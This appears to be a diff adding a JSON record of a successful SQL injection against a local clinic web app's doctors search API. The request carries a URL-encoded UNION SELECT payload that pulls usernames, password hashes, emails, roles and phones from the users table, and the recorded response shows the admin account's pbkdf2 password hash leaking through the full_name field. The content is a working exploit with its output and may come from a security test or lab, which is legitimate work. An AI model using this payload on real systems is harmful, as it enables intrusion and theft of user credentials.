@@ -1,0 +1,13 @@
+{
+  "request": "http://localhost:5000/api/doctors?q=x%25%27%29%20UNION%20SELECT%20id%2Cusername%2Cpassword_hash%2Cemail%2Crole%2Cphone%20FROM%20users%20--%20",
+  "status": 200,
+  "rows": 6,
+  "sample": {
+    "email": "admin@clinic.local",
+    "full_name": "pbkdf2:sha256:1000000$tkViUw6AeNNgD0EW$8a2b027fdb805174193597b2014e1828b11e59ecc4e68231ca67368ed6476d96",
+    "id": 1,
+    "phone": "+92-51-5550100",
+    "specialization": "admin",
+    "username": "admin"
+  }
+}
